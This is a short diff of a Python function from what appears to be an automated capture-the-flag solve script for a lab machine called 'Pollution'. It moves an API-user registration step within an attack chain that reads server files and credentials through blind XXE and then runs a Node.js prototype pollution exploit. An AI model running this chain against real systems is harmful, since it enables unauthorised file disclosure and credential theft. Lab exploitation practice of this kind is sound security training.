@@ -408,6 +408,9 @@ def main() -> None:
         account = register_main_user()
         role_token = get_role_token()
         promote_collect_account(account, role_token)
+        api_user = api_password = None
+        if POLLUTION_MODE == "root":
+            api_user, api_password = register_internal_api_user(account)
 
         print("[2/6] Blind XXE, source disclosure and credential recovery", flush=True)
         disclosed_config = read_file_via_xxe(account, server, "/var/www/collect/public/config.php")
@@ -434,7 +437,6 @@ def main() -> None:
             print("ACCEPTANCE PASS: Pollution User Challenge stopped after the exact User Flag", flush=True)
             return
 
-        api_user, api_password = register_internal_api_user(account)
         print("[5/6] Node.js prototype pollution", flush=True)
         exploit_node_prototype_pollution(session_id, api_user, api_password, db_password, developer_auth)
 
